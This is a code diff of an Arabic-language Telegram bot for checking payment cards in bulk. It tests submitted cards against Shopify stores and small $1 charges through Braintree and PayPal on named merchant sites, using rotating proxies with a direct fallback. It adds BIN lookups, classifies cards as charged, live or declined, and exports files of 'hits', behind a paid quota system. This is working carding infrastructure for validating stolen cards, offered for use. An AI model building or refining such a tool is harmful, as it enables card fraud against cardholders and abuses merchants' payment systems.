@@ -1,4 +1,4 @@
-"""بوت فحص البطاقات — نسخة نهائية + كل الحلول."""
+"""بوت فحص البطاقات — نسخة نهائية كاملة."""
 import asyncio
 import html
 import io
@@ -15,6 +15,7 @@ from telegram.ext import (Application, CallbackQueryHandler, CommandHandler,
 from werkzeug.serving import make_server
 
 import admin_panel as ADM
+import bin_lookup
 import braintree_engine as BE
 import db as DB
 import paypal_direct as PPD
@@ -123,13 +124,10 @@ WELCOME = (
     f"<i>{CREDIT}</i>\n\n"
     "<b>📖 الأوامر:</b>\n"
     "🔎 <code>/chk site.com card</code> — Shopify\n"
-    "💳 <code>/st card</code> — Braintree $1\n"
-    "💰 <code>/pp card</code> — PayPal $1\n"
+    "💳 <code>/st card</code> — Braintree\n"
+    "💰 <code>/pp card</code> — PayPal\n"
     "💎 <code>/ppd card</code> — PayPal Direct\n"
-    "📄 <code>/mchk site.com</code> — Shopify ملف\n"
-    "🗂 <code>/mst</code> — Braintree ملف\n"
-    "💳 <code>/mpp</code> — PayPal ملف\n"
-    "💎 <code>/mppd</code> — PayPal Direct ملف\n"
+    "📄 <code>/mchk</code> / <code>/mst</code> / <code>/mpp</code> / <code>/mppd</code>\n"
     "🔑 <code>/redeem</code> — تفعيل مفتاح\n"
     "👤 <code>/me</code> — حسابي\n\n"
     "💡 البوت يستخدم بروكسياته تلقائياً"
@@ -142,6 +140,42 @@ def quota_line(u):
         return (f"♾️ <b>{DB.remaining(u)}</b>/{DB.PRO_DAILY} · "
                 f"<code>{html.escape(eff['key'])}</code>")
     return f"🎁 مجاني · متبقي اليوم: <b>{DB.remaining(u)}</b>/{DB.FREE_DAILY}"
+
+
+def format_card_result(card, r, bin_info, user_name, proxy_ok, gate_name):
+    """عرض تفاصيل البطاقة بشكل احترافي."""
+    raw = (r.get("message") or "-")[:80]
+    status = r.get("status", "ERROR")
+
+    status_map = {
+        "CHARGED": "✅ Charged",
+        "APPROVED": "✅ Live",
+        "LIVE": "✅ Live",
+        "3DS": "🔐 3DS",
+        "DECLINED": "❌ Declined",
+        "ERROR": "🛠 Error",
+    }
+    status_text = status_map.get(status, f"❔ {status}")
+    proxy_icon = "🟢" if proxy_ok else "🔴"
+    proxy_label = "Live" if proxy_ok else "Direct"
+    flag = bin_info.get("country_flag") or ""
+
+    txt = (
+        f"💳 <b>Card :</b> <code>{html.escape(mask(card))}</code>\n"
+        f"⸺⸺⸺⸺⸺\n"
+        f"🏦 <b>Gate :</b> {html.escape(gate_name)}\n"
+        f"📝 <b>Raw :</b> <code>{html.escape(raw)}</code>\n"
+        f"📊 <b>Status :</b> {status_text}\n"
+        f"⸺⸺⸺⸺⸺\n"
+        f"🏛 <b>Bank :</b> {html.escape(bin_info['bank'])}\n"
+        f"💳 <b>Type :</b> {html.escape(bin_info['brand'])} · {html.escape(bin_info['type'])}\n"
+        f"🌍 <b>Country :</b> {html.escape(bin_info['country'])} {flag}\n"
+        f"⸺⸺⸺⸺⸺\n"
+        f"👤 <b>User :</b> {html.escape(user_name)}\n"
+        f"🌐 <b>Proxy :</b> {proxy_label} {proxy_icon}\n"
+        f"⸺⸺⸺⸺⸺"
+    )
+    return txt
 
 
 # ---------------- basic ----------------
@@ -174,13 +208,6 @@ async def me_cmd(update: Update, _):
             f"🌐 <b>البروكسيات المتاحة:</b> {count}\n\n"
             f"{quota_line(u)}"
         )
-        purchases = DB.list_purchases(u["tg_id"], limit=5)
-        if purchases:
-            txt += "\n\n🛒 <b>آخر المشتريات:</b>\n"
-            for p in purchases:
-                date = time.strftime("%Y-%m-%d", time.localtime(p["created_at"]))
-                txt += f"  • {p['item_type']}:{p['item_id']} — ${p['amount']:.2f} ({date})\n"
-
         await update.message.reply_text(txt, parse_mode=ParseMode.HTML,
                                         reply_markup=kb_main(u["tg_id"]))
     except Exception as e:
@@ -198,11 +225,7 @@ async def prices_text():
 async def buy_proxy_text():
     txt = (
         "<b>🌐 شراء بروكسيات</b>\n\n"
-        "💡 <b>ملاحظة:</b> البوت يستخدم بروكسياته تلقائياً للفحص — "
-        "لن تحتاج شراء شيء لاستخدام البوت.\n\n"
-        "هذه الباقات <b>لاستخدامك خارج البوت</b>:\n"
-        "(تطبيقات، أدوات، اختبارات، إلخ)\n\n"
-        "<b>الباقات:</b>\n"
+        "💡 البوت يستخدم بروكسياته تلقائياً — هذه الباقات للاستخدام الخارجي.\n\n"
     )
     for key, pack in DB.PROXY_PACKS.items():
         txt += f"• <b>{pack['name']}</b> — <b>${pack['price']:.2f}</b> ({pack['days']} يوم)\n"
@@ -257,7 +280,7 @@ async def proxy_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if not is_admin(u["tg_id"]):
         return await update.message.reply_text(
             "🌐 البروكسيات تُدار من قبل الإدارة.\n"
-            "📞 تواصل مع الأدمن إذا كنت تحتاج بروكسيات.",
+            "📞 تواصل مع الأدمن.",
             reply_markup=kb_main(u["tg_id"]))
     rows = DB.proxies_of(u["tg_id"])
     head = f"🌐 <b>بروكسياتك (أدمن)</b> — {len(rows)}/{MAX_PROXIES}\n"
@@ -306,7 +329,7 @@ async def send_charged(bot, tg_id, r):
         await bot.send_message(tg_id, txt, parse_mode=ParseMode.HTML,
                                disable_web_page_preview=True)
     except Exception as e:
-        log.warning("send_charged to %s failed: %s", tg_id, e)
+        log.warning("send_charged failed: %s", e)
 
 
 async def send_live(bot, tg_id, r):
@@ -322,7 +345,7 @@ async def send_live(bot, tg_id, r):
         await bot.send_message(tg_id, txt, parse_mode=ParseMode.HTML,
                                disable_web_page_preview=True)
     except Exception as e:
-        log.warning("send_live to %s failed: %s", tg_id, e)
+        log.warning("send_live failed: %s", e)
 
 
 async def send_3ds(bot, tg_id, r):
@@ -338,7 +361,7 @@ async def send_3ds(bot, tg_id, r):
         await bot.send_message(tg_id, txt, parse_mode=ParseMode.HTML,
                                disable_web_page_preview=True)
     except Exception as e:
-        log.warning("send_3ds to %s failed: %s", tg_id, e)
+        log.warning("send_3ds failed: %s", e)
 
 
 async def push_hit(bot, user_tg, r):
@@ -370,19 +393,6 @@ ICONS = {"CHARGED": "✅", "APPROVED": "⚡", "LIVE": "⚡", "3DS": "🔐",
 
 PROXY_ERRORS = ("proxy", "connection", "disconnected", "aborted", "tunnel",
                 "remote end", "timeout", "مهلة")
-
-
-def rtext(r):
-    L = [f"{ICONS.get(r['status'], '❔')} <b>{r['status']}</b>",
-         f"💳 <code>{html.escape(r['card'])}</code>"]
-    if r.get("price"):
-        L.append(f"💰 {html.escape(str(r['price']))}")
-    if r.get("order"):
-        L.append(f"🆔 <code>{html.escape(r['order'])}</code>")
-    if r.get("message"):
-        L.append(f"📝 {html.escape(r['message'][:200])}")
-    L.append(f"⏱ {r.get('elapsed', 0)}s")
-    return "\n".join(L)
 
 
 def is_proxy_error(r):
@@ -430,128 +440,91 @@ async def gate(update, u, n):
     return n
 
 
-def get_proxy_for_user(u):
+def get_user_name(u):
+    fn = u.get("first_name") or ""
+    un = u.get("username") or ""
+    if fn and un:
+        return f"{fn} • @{un}"
+    return fn or (f"@{un}" if un else str(u.get("tg_id", "")))
+
+
+async def run_check_with_fallback(check_fn, u, card):
+    """يفحص البطاقة: ببروكسي (3 محاولات) ثم بدون بروكسي.
+    يرجع (result, proxy_ok).
+    """
     rows = DB.proxies_of(u["tg_id"])
-    if rows:
-        px = PX.POOL.next(u["tg_id"], rows)
-        return px
-    return None
-
-
-async def no_proxy_msg(update):
-    return await update.message.reply_text(
-        "⏳ <b>جارٍ تجهيز البروكسيات...</b>\n\n"
-        "لم تكتمل دورة الجلب بعد. حاول بعد دقيقة.\n"
-        "📞 أو تواصل مع الأدمن.",
-        parse_mode=ParseMode.HTML)
-
-
-async def proxy_dead_msg(update):
-    return await update.message.reply_text(
-        "⚠️ <b>البروكسيات الحالية ميتة</b>\n\n"
-        "🔧 الإدارة تعمل على تحديثها.\n"
-        "⏳ حاول بعد 5-10 دقائق.",
-        parse_mode=ParseMode.HTML,
-        reply_markup=kb_main(update.effective_user.id))
-
-
-async def try_with_proxies(update, u, check_fn, *args, **kwargs):
-    """يحاول الفحص بعدة بروكسيات حتى ينجح."""
-    rows = DB.proxies_of(u["tg_id"])
-    if not rows:
-        await no_proxy_msg(update)
-        return None
-
-    tries = min(PROXY_TRIES, len(rows))
     last_r = None
 
-    for i in range(tries):
-        px = PX.POOL.next(u["tg_id"], rows)
-        if not px:
-            continue
-        proxy_url = px["url"]
-
-        try:
-            r = await asyncio.wait_for(
-                check_fn(*args, proxy=proxy_url, log=log.info, **kwargs),
-                timeout=SINGLE_TIMEOUT)
-        except asyncio.TimeoutError:
-            r = {"status": "ERROR", "message": "مهلة", "card": "",
-                 "elapsed": SINGLE_TIMEOUT, "proxy": proxy_url}
-        except Exception as e:
-            r = {"status": "ERROR", "message": f"{type(e).__name__}",
-                 "card": "", "elapsed": 0, "proxy": proxy_url}
-
-        proxy_fail = is_proxy_error(r)
-        try:
-            DB.report_proxy(px["id"], not proxy_fail)
-        except Exception:
-            pass
-
-        last_r = r
-        if not proxy_fail:
-            break
-
-    return last_r
-
-
-# ---------------- Shopify ----------------
-async def do_check_shopify(card, site, mode, tg, proxy_url):
-    card = normalize_card(card)
-    p = parse_card(card)
-    if not p:
-        return {"status": "ERROR", "message": "صيغة غير صالحة", "card": mask(card),
-                "site": site, "elapsed": 0, "proxy": "-"}
-
-    async with SEM:
-        try:
-            r = await asyncio.wait_for(
-                CHECKER.check(site, *p, mode=mode,
-                              proxy=proxy_url, log=log.info),
-                timeout=SINGLE_TIMEOUT
-            )
-        except asyncio.TimeoutError:
-            r = {"status": "ERROR", "message": "مهلة", "card": mask(card),
-                 "elapsed": SINGLE_TIMEOUT, "proxy": proxy_url, "site": site}
-    return r
-
-
-async def run_single_shopify(update, u, site, card, mode):
-    if not await gate(update, u, 1):
-        return
-    BUSY.add(u["tg_id"])
-    try:
-        rows = DB.proxies_of(u["tg_id"])
-        if not rows:
-            return await no_proxy_msg(update)
-
-        m = await update.message.reply_text(
-            f"🔄 فحص Shopify {html.escape(mask(card))}...",
-            parse_mode=ParseMode.HTML)
-
+    if rows:
         tries = min(PROXY_TRIES, len(rows))
-        r = None
         for i in range(tries):
             px = PX.POOL.next(u["tg_id"], rows)
             if not px:
                 continue
             try:
                 r = await asyncio.wait_for(
-                    do_check_shopify(card, site, mode, u["tg_id"], px["url"]),
-                    timeout=SINGLE_TIMEOUT + 10)
+                    check_fn(proxy=px["url"]),
+                    timeout=SINGLE_TIMEOUT)
             except asyncio.TimeoutError:
-                r = {"status": "ERROR", "message": "مهلة", "card": mask(card),
-                     "elapsed": SINGLE_TIMEOUT, "proxy": px["url"]}
-            DB.report_proxy(px["id"], not is_proxy_error(r))
-            if not is_proxy_error(r):
-                break
+                r = {"status": "ERROR", "message": "مهلة",
+                     "card": mask(card), "elapsed": SINGLE_TIMEOUT,
+                     "proxy": px["url"]}
+            except Exception as e:
+                r = {"status": "ERROR", "message": f"{type(e).__name__}",
+                     "card": mask(card), "elapsed": 0,
+                     "proxy": px["url"]}
 
-        if is_proxy_error(r):
-            return await proxy_dead_msg(update)
+            is_fail = is_proxy_error(r)
+            DB.report_proxy(px["id"], not is_fail)
+            last_r = r
+            if not is_fail:
+                return r, True
 
+    # fallback: بدون بروكسي
+    try:
+        r = await asyncio.wait_for(
+            check_fn(proxy=None),
+            timeout=SINGLE_TIMEOUT)
+    except asyncio.TimeoutError:
+        r = {"status": "ERROR", "message": "مهلة",
+             "card": mask(card), "elapsed": SINGLE_TIMEOUT, "proxy": "direct"}
+    except Exception as e:
+        r = {"status": "ERROR", "message": f"{type(e).__name__}",
+             "card": mask(card), "elapsed": 0, "proxy": "direct"}
+
+    return r, False
+
+
+# ---------------- Shopify ----------------
+async def run_single_shopify(update, u, site, card, mode):
+    if not await gate(update, u, 1):
+        return
+    BUSY.add(u["tg_id"])
+    try:
+        p = parse_card(normalize_card(card))
+        if not p:
+            return await update.message.reply_text("❌ صيغة البطاقة غير صالحة.")
+
+        bin_info = await bin_lookup.lookup(p[0][:6])
+        user_name = get_user_name(u)
+
+        m = await update.message.reply_text(
+            f"🔄 فحص Shopify {html.escape(mask(card))}...",
+            parse_mode=ParseMode.HTML)
+
+        async def check_fn(proxy=None):
+            return await CHECKER.check(site, *p, mode=mode,
+                                        proxy=proxy, log=log.info)
+
+        r, proxy_ok = await run_check_with_fallback(check_fn, u, card)
         DB.add_usage(u["tg_id"], 1)
-        await m.edit_text(rtext(r) + "\n\n" + quota_line(DB.get_user(u['tg_id'])),
-                          parse_mode=ParseMode.HTML, reply_markup=kb_main(u["tg_id"]),
+
+        gate_name = f"Shopify Payments [{r.get('price') or 'N/A'}]"
+        txt = format_card_result(card, r, bin_info, user_name, proxy_ok, gate_name)
+        txt += f"\n\n{quota_line(DB.get_user(u['tg_id']))}"
+
+        await m.edit_text(txt, parse_mode=ParseMode.HTML,
+                          reply_markup=kb_main(u["tg_id"]),
                           disable_web_page_preview=True)
         await push_hit(update.get_bot(), u["tg_id"], r)
     finally:
@@ -573,10 +546,6 @@ async def run_bulk_shopify(update, u, site, raw, mode):
     if not cards:
         return await update.message.reply_text("❌ لا بطاقات صالحة.")
 
-    rows = DB.proxies_of(u["tg_id"])
-    if not rows:
-        return await no_proxy_msg(update)
-
     allowed = await gate(update, u, len(cards))
     if not allowed:
         return
@@ -595,28 +564,26 @@ async def run_bulk_shopify(update, u, site, raw, mode):
 
     msg = await update.message.reply_text(
         f"📊 <b>Shopify — {total} بطاقة</b>\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
         f"{progress_bar(0, total)} 0%\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
         f"⏱ بانتظار أول نتيجة...{note}",
         parse_mode=ParseMode.HTML)
 
     res, done, last, t0 = [], 0, 0.0, time.time()
 
     async def one(c):
+        p = parse_card(normalize_card(c))
+        if not p:
+            return {"status": "ERROR", "message": "صيغة غير صالحة",
+                    "card": mask(c), "elapsed": 0, "proxy": "-"}
+        async def check_fn(proxy=None):
+            return await CHECKER.check(site, *p, mode=mode,
+                                        proxy=proxy, log=log.info)
         try:
-            px = PX.POOL.next(tg, rows)
-            if not px:
-                return {"status": "ERROR", "message": "لا بروكسي", "card": mask(c),
-                        "elapsed": 0, "proxy": "-"}
-            r = await asyncio.wait_for(
-                do_check_shopify(c, site, mode, tg, px["url"]),
-                timeout=SINGLE_TIMEOUT + 10)
-            DB.report_proxy(px["id"], not is_proxy_error(r))
+            r, _ = await run_check_with_fallback(check_fn, u, c)
             return r
-        except asyncio.TimeoutError:
-            return {"status": "ERROR", "message": "مهلة", "card": mask(c),
-                    "elapsed": SINGLE_TIMEOUT, "proxy": "-"}
+        except Exception as e:
+            return {"status": "ERROR", "message": f"{type(e).__name__}",
+                    "card": mask(c), "elapsed": 0, "proxy": "-"}
 
     tasks = [asyncio.create_task(one(c)) for c in cards]
     try:
@@ -642,17 +609,10 @@ async def run_bulk_shopify(update, u, site, raw, mode):
 
                 board = (
                     f"📊 <b>Shopify</b> — {done}/{total}\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
                     f"{progress_bar(done, total)} {pct}%\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"✅ CHARGED   · {c.get('CHARGED', 0)}\n"
-                    f"⚡ APPROVED  · {c.get('APPROVED', 0) + c.get('LIVE', 0)}\n"
-                    f"🔐 3DS       · {c.get('3DS', 0)}\n"
-                    f"❌ DECLINED  · {c.get('DECLINED', 0)}\n"
-                    f"🛠 ERROR     · {c.get('ERROR', 0) + c.get('UNKNOWN', 0)}\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"⚡ {speed:.1f}/s · ⏱ متبقي ~{eta}s\n"
-                    f"🕐 {int(elapsed)}s / {total} بطاقة"
+                    f"✅ {c.get('CHARGED', 0)} · ⚡ {c.get('APPROVED', 0) + c.get('LIVE', 0)}\n"
+                    f"🔐 {c.get('3DS', 0)} · ❌ {c.get('DECLINED', 0)} · 🛠 {c.get('ERROR', 0)}\n"
+                    f"⚡ {speed:.1f}/s · ⏱ ~{eta}s"
                 )
                 try:
                     await msg.edit_text(board, parse_mode=ParseMode.HTML)
@@ -668,20 +628,12 @@ async def run_bulk_shopify(update, u, site, raw, mode):
 
     hits = [r for r in res if r["status"] in ("CHARGED", "APPROVED", "LIVE", "3DS")]
     c = {}
-    err_reasons = {}
     for x in res:
         c[x["status"]] = c.get(x["status"], 0) + 1
-        if x["status"] == "ERROR":
-            reason = (x.get("message") or "?")[:40]
-            err_reasons[reason] = err_reasons.get(reason, 0) + 1
-    summary = f"<b>📊 Shopify — خلاصة</b> — {total}\n" + " · ".join(
+    summary = f"<b>📊 خلاصة</b> — {total}\n" + " · ".join(
         f"{ICONS.get(k, '❔')} {k}: <b>{v}</b>" for k, v in sorted(c.items()))
     if bad:
         summary += f"\nسطور خربانة: {bad}"
-    if err_reasons:
-        summary += "\n\n❌ <b>أسباب الفشل:</b>\n"
-        for reason, cnt in sorted(err_reasons.items(), key=lambda x: -x[1])[:5]:
-            summary += f"  • {html.escape(reason)}: <b>{cnt}</b>\n"
     await msg.edit_text(summary, parse_mode=ParseMode.HTML,
                         reply_markup=kb_main(tg))
 
@@ -689,12 +641,10 @@ async def run_bulk_shopify(update, u, site, raw, mode):
     if hits:
         body = "\n".join(
             f"{r['card']}|{r['status']}|{r.get('message') or '-'}|{r.get('order') or '-'}"
-            for r in hits
-        )
+            for r in hits)
         await update.message.reply_document(
-            document=io.BytesIO(body.encode()),
-            filename=f"shopify_hits_{stamp}.txt",
-            caption=f"✅ {len(hits)} صابة Shopify — {CREDIT}")
+            document=io.BytesIO(body.encode()), filename=f"shopify_hits_{stamp}.txt",
+            caption=f"✅ {len(hits)} صابة — {CREDIT}")
 
 
 # ---------------- Braintree ----------------
@@ -707,67 +657,25 @@ async def run_single_braintree(update, u, card):
         if not p:
             return await update.message.reply_text("❌ صيغة البطاقة غير صالحة.")
 
-        rows = DB.proxies_of(u["tg_id"])
-        if not rows:
-            return await no_proxy_msg(update)
+        bin_info = await bin_lookup.lookup(p["cc"][:6])
+        user_name = get_user_name(u)
 
         m = await update.message.reply_text(
-            f"💳 <b>Braintree $1</b>\n"
-            f"💳 <code>{html.escape(mask(card))}</code>\n"
-            f"⏱ جاري الفحص...",
+            f"💳 فحص Braintree {html.escape(mask(card))}...",
             parse_mode=ParseMode.HTML)
 
-        async def progress_updater():
-            secs = 0
-            while True:
-                await asyncio.sleep(10)
-                secs += 10
-                try:
-                    await m.edit_text(
-                        f"💳 <b>Braintree $1</b>\n"
-                        f"💳 <code>{html.escape(mask(card))}</code>\n"
-                        f"⏱ {secs}s...",
-                        parse_mode=ParseMode.HTML)
-                except Exception:
-                    pass
+        async def check_fn(proxy=None):
+            return await BRAINTREE.check(p["cc"], p["mm"], p["yy"], p["cvv"],
+                                          proxy=proxy, log=log.info)
 
-        prog_task = asyncio.create_task(progress_updater())
-        try:
-            tries = min(PROXY_TRIES, len(rows))
-            r = None
-            for i in range(tries):
-                px = PX.POOL.next(u["tg_id"], rows)
-                if not px:
-                    continue
-                try:
-                    r = await asyncio.wait_for(
-                        BRAINTREE.check(p["cc"], p["mm"], p["yy"], p["cvv"],
-                                        proxy=px["url"], log=log.info),
-                        timeout=SINGLE_TIMEOUT)
-                except asyncio.TimeoutError:
-                    r = {"status": "ERROR", "message": "مهلة",
-                         "card": mask(card), "elapsed": SINGLE_TIMEOUT,
-                         "proxy": px["url"], "site": "vitabase.com"}
-                except Exception as e:
-                    r = {"status": "ERROR", "message": f"{type(e).__name__}",
-                         "card": mask(card), "elapsed": 0,
-                         "proxy": px["url"], "site": "vitabase.com"}
-                DB.report_proxy(px["id"], not is_proxy_error(r))
-                if not is_proxy_error(r):
-                    break
-        finally:
-            prog_task.cancel()
-            try:
-                await prog_task
-            except asyncio.CancelledError:
-                pass
-
-        if is_proxy_error(r):
-            return await proxy_dead_msg(update)
-
+        r, proxy_ok = await run_check_with_fallback(check_fn, u, card)
         DB.add_usage(u["tg_id"], 1)
-        await m.edit_text(rtext(r) + "\n\n" + quota_line(DB.get_user(u['tg_id'])),
-                          parse_mode=ParseMode.HTML,
+
+        txt = format_card_result(card, r, bin_info, user_name, proxy_ok,
+                                  "Braintree $1")
+        txt += f"\n\n{quota_line(DB.get_user(u['tg_id']))}"
+
+        await m.edit_text(txt, parse_mode=ParseMode.HTML,
                           reply_markup=kb_main(u["tg_id"]),
                           disable_web_page_preview=True)
         await push_hit(update.get_bot(), u["tg_id"], r)
@@ -790,10 +698,6 @@ async def run_bulk_braintree(update, u, raw):
     if not cards:
         return await update.message.reply_text("❌ لا بطاقات صالحة.")
 
-    rows = DB.proxies_of(u["tg_id"])
-    if not rows:
-        return await no_proxy_msg(update)
-
     allowed = await gate(update, u, len(cards))
     if not allowed:
         return
@@ -811,32 +715,23 @@ async def run_bulk_braintree(update, u, raw):
     total = len(cards)
 
     msg = await update.message.reply_text(
-        f"💳 <b>Braintree $1 — {total} بطاقة</b>\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"💳 <b>Braintree — {total} بطاقة</b>\n"
+        f"{progress_bar(0, total)} 0%\n"
         f"⏱ بانتظار أول نتيجة...{note}",
         parse_mode=ParseMode.HTML)
 
     res, done, last, t0 = [], 0, 0.0, time.time()
 
     async def one(c):
+        async def check_fn(proxy=None):
+            return await BRAINTREE.check(c["cc"], c["mm"], c["yy"], c["cvv"],
+                                          proxy=proxy, log=log.info)
         try:
-            px = PX.POOL.next(tg, rows)
-            if not px:
-                return {"status": "ERROR", "message": "لا بروكسي", "card": mask(c["cc"]),
-                        "elapsed": 0, "proxy": "-", "site": "vitabase.com"}
-            r = await asyncio.wait_for(
-                BRAINTREE.check(c["cc"], c["mm"], c["yy"], c["cvv"],
-                                proxy=px["url"], log=log.info),
-                timeout=SINGLE_TIMEOUT)
-            DB.report_proxy(px["id"], not is_proxy_error(r))
+            r, _ = await run_check_with_fallback(check_fn, u, f"{c['cc']}|{c['mm']}|{c['yy']}|{c['cvv']}")
             return r
-        except asyncio.TimeoutError:
-            return {"status": "ERROR", "message": "مهلة", "card": mask(c["cc"]),
-                    "elapsed": SINGLE_TIMEOUT, "proxy": "-", "site": "vitabase.com"}
         except Exception as e:
             return {"status": "ERROR", "message": f"{type(e).__name__}",
-                    "card": mask(c["cc"]), "elapsed": 0,
-                    "proxy": "-", "site": "vitabase.com"}
+                    "card": mask(c["cc"]), "elapsed": 0, "proxy": "-"}
 
     tasks = [asyncio.create_task(one(c)) for c in cards]
     try:
@@ -861,18 +756,11 @@ async def run_bulk_braintree(update, u, raw):
                 eta = int((total - done) / speed) if speed > 0 else 0
 
                 board = (
-                    f"💳 <b>Braintree $1</b> — {done}/{total}\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"💳 <b>Braintree</b> — {done}/{total}\n"
                     f"{progress_bar(done, total)} {pct}%\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"✅ CHARGED   · {c.get('CHARGED', 0)}\n"
-                    f"⚡ APPROVED  · {c.get('APPROVED', 0) + c.get('LIVE', 0)}\n"
-                    f"🔐 3DS       · {c.get('3DS', 0)}\n"
-                    f"❌ DECLINED  · {c.get('DECLINED', 0)}\n"
-                    f"🛠 ERROR     · {c.get('ERROR', 0)}\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"⚡ {speed:.1f}/s · ⏱ متبقي ~{eta}s\n"
-                    f"🕐 {int(elapsed)}s / {total} بطاقة"
+                    f"✅ {c.get('CHARGED', 0)} · ⚡ {c.get('APPROVED', 0) + c.get('LIVE', 0)}\n"
+                    f"🔐 {c.get('3DS', 0)} · ❌ {c.get('DECLINED', 0)} · 🛠 {c.get('ERROR', 0)}\n"
+                    f"⚡ {speed:.1f}/s · ⏱ ~{eta}s"
                 )
                 try:
                     await msg.edit_text(board, parse_mode=ParseMode.HTML)
@@ -888,29 +776,20 @@ async def run_bulk_braintree(update, u, raw):
 
     hits = [r for r in res if r["status"] in ("CHARGED", "APPROVED", "LIVE", "3DS")]
     c = {}
-    err_reasons = {}
     for x in res:
         c[x["status"]] = c.get(x["status"], 0) + 1
-        if x["status"] == "ERROR":
-            reason = (x.get("message") or "?")[:40]
-            err_reasons[reason] = err_reasons.get(reason, 0) + 1
     summary = f"<b>💳 Braintree — خلاصة</b> — {total}\n" + " · ".join(
         f"{ICONS.get(k, '❔')} {k}: <b>{v}</b>" for k, v in sorted(c.items()))
     if bad:
         summary += f"\nسطور خربانة: {bad}"
-    if err_reasons:
-        summary += "\n\n❌ <b>أسباب الفشل:</b>\n"
-        for reason, cnt in sorted(err_reasons.items(), key=lambda x: -x[1])[:5]:
-            summary += f"  • {html.escape(reason)}: <b>{cnt}</b>\n"
     await msg.edit_text(summary, parse_mode=ParseMode.HTML,
                         reply_markup=kb_main(tg))
 
     stamp = time.strftime("%Y%m%d-%H%M%S")
     if hits:
         body = "\n".join(
-            f"{r['card']}|{r['status']}|{r.get('message') or '-'}|{r.get('order') or '-'}"
-            for r in hits
-        )
+            f"{r['card']}|{r['status']}|{r.get('message') or '-'}"
+            for r in hits)
         await update.message.reply_document(
             document=io.BytesIO(body.encode()),
             filename=f"braintree_hits_{stamp}.txt",
@@ -927,67 +806,24 @@ async def run_single_paypal(update, u, card):
         if not p:
             return await update.message.reply_text("❌ صيغة البطاقة غير صالحة.")
 
-        rows = DB.proxies_of(u["tg_id"])
-        if not rows:
-            return await no_proxy_msg(update)
+        bin_info = await bin_lookup.lookup(p["cc"][:6])
+        user_name = get_user_name(u)
 
         m = await update.message.reply_text(
-            f"💰 <b>PayPal $1</b>\n"
-            f"💳 <code>{html.escape(mask(card))}</code>\n"
-            f"⏱ جاري الفحص...",
+            f"💰 فحص PayPal {html.escape(mask(card))}...",
             parse_mode=ParseMode.HTML)
 
-        async def progress_updater():
-            secs = 0
-            while True:
-                await asyncio.sleep(10)
-                secs += 10
-                try:
-                    await m.edit_text(
-                        f"💰 <b>PayPal $1</b>\n"
-                        f"💳 <code>{html.escape(mask(card))}</code>\n"
-                        f"⏱ {secs}s...",
-                        parse_mode=ParseMode.HTML)
-                except Exception:
-                    pass
+        async def check_fn(proxy=None):
+            return await PAYPAL.check(p["cc"], p["mm"], p["yy"], p["cvv"],
+                                       proxy=proxy, log=log.info)
 
-        prog_task = asyncio.create_task(progress_updater())
-        try:
-            tries = min(PROXY_TRIES, len(rows))
-            r = None
-            for i in range(tries):
-                px = PX.POOL.next(u["tg_id"], rows)
-                if not px:
-                    continue
-                try:
-                    r = await asyncio.wait_for(
-                        PAYPAL.check(p["cc"], p["mm"], p["yy"], p["cvv"],
-                                     proxy=px["url"], log=log.info),
-                        timeout=SINGLE_TIMEOUT)
-                except asyncio.TimeoutError:
-                    r = {"status": "ERROR", "message": "مهلة",
-                         "card": mask(card), "elapsed": SINGLE_TIMEOUT,
-                         "proxy": px["url"], "site": "scienceforthechurch.org"}
-                except Exception as e:
-                    r = {"status": "ERROR", "message": f"{type(e).__name__}",
-                         "card": mask(card), "elapsed": 0,
-                         "proxy": px["url"], "site": "scienceforthechurch.org"}
-                DB.report_proxy(px["id"], not is_proxy_error(r))
-                if not is_proxy_error(r):
-                    break
-        finally:
-            prog_task.cancel()
-            try:
-                await prog_task
-            except asyncio.CancelledError:
-                pass
-
-        if is_proxy_error(r):
-            return await proxy_dead_msg(update)
-
+        r, proxy_ok = await run_check_with_fallback(check_fn, u, card)
         DB.add_usage(u["tg_id"], 1)
-        await m.edit_text(rtext(r) + "\n\n" + quota_line(DB.get_user(u['tg_id'])),
-                          parse_mode=ParseMode.HTML,
+
+        txt = format_card_result(card, r, bin_info, user_name, proxy_ok, "PayPal $1")
+        txt += f"\n\n{quota_line(DB.get_user(u['tg_id']))}"
+
+        await m.edit_text(txt, parse_mode=ParseMode.HTML,
                           reply_markup=kb_main(u["tg_id"]),
                           disable_web_page_preview=True)
         await push_hit(update.get_bot(), u["tg_id"], r)
@@ -1010,10 +846,6 @@ async def run_bulk_paypal(update, u, raw):
     if not cards:
         return await update.message.reply_text("❌ لا بطاقات صالحة.")
 
-    rows = DB.proxies_of(u["tg_id"])
-    if not rows:
-        return await no_proxy_msg(update)
-
     allowed = await gate(update, u, len(cards))
     if not allowed:
         return
@@ -1031,33 +863,23 @@ async def run_bulk_paypal(update, u, raw):
     total = len(cards)
 
     msg = await update.message.reply_text(
-        f"💰 <b>PayPal $1 — {total} بطاقة</b>\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"💰 <b>PayPal — {total} بطاقة</b>\n"
+        f"{progress_bar(0, total)} 0%\n"
         f"⏱ بانتظار أول نتيجة...{note}",
         parse_mode=ParseMode.HTML)
 
     res, done, last, t0 = [], 0, 0.0, time.time()
 
     async def one(c):
+        async def check_fn(proxy=None):
+            return await PAYPAL.check(c["cc"], c["mm"], c["yy"], c["cvv"],
+                                       proxy=proxy, log=log.info)
         try:
-            px = PX.POOL.next(tg, rows)
-            if not px:
-                return {"status": "ERROR", "message": "لا بروكسي", "card": mask(c["cc"]),
-                        "elapsed": 0, "proxy": "-", "site": "scienceforthechurch.org"}
-            r = await asyncio.wait_for(
-                PAYPAL.check(c["cc"], c["mm"], c["yy"], c["cvv"],
-                             proxy=px["url"], log=log.info),
-                timeout=SINGLE_TIMEOUT)
-            DB.report_proxy(px["id"], not is_proxy_error(r))
+            r, _ = await run_check_with_fallback(check_fn, u, f"{c['cc']}|{c['mm']}|{c['yy']}|{c['cvv']}")
             return r
-        except asyncio.TimeoutError:
-            return {"status": "ERROR", "message": "مهلة", "card": mask(c["cc"]),
